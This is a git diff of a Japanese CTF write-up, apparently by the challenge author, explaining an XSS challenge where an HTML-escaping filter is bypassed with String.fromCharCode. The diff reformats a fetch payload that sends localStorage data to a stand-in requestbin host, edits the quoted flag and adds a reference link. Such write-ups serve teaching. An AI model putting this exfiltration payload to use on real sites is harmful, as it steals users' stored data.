@@ -95,10 +95,7 @@ function escapeHTML(string) {
 そして、LocalStorageを窃取したいので以下のようなJavaScriptのコードを埋め込もうとします。
 
 ```js
-fetch(
-  "https://requestbin.example.com/?ctf4bflag=" +
-    encodeURI(localStorage.getItem("memo")),
-);
+fetch("https://requestbin.example.com/?ctf4bflag=" + encodeURI(localStorage.getItem("memo")));
 ```
 
 しかし`/magic?token=`APIでトークンがレスポンスに埋め込まれるときに`escapeHTML`関数によってHTMLエスケープされます。よって`String.fromCharCode`を使って`&<>"'`を含まない文字列でこのXSSを作ると
@@ -120,7 +117,7 @@ https://requestbin.example.com/?ctf4bflag=ctf4b%7Bw0w_y0ur_skil1ful_3xploi7_c0de
 が飛んできてフラグ
 
 ```
-ctf4b{w0w_y0ur_skil1ful_3xploi7_c0de_1s_lik3_4_ma6ic_7rick}
+ctf4b{w0w_y0ur_skil1full_3xploi7_c0de_1s_lik3_4_ma6ic_7rick}
 ```
 
 が取得できます。
@@ -132,3 +129,5 @@ ctf4b{w0w_y0ur_skil1ful_3xploi7_c0de_1s_lik3_4_ma6ic_7rick}
 また、`&<>"'`を含まない文字列でJavaScriptコードを作る方法はいろいろあるので参加された方のwriteupを見るのが楽しみです。
 
 今回はご参加ありがとうございました。
+
+> 本問題やWebセキュリティの基礎については[Magicで学ぶWebセキュリティ - SECCON Beginners Live 2021 (Speaker Deck)](https://speakerdeck.com/hi120ki/magicdexue-buwebsekiyuritei-seccon-beginners-live-2021)も参考にしてください。
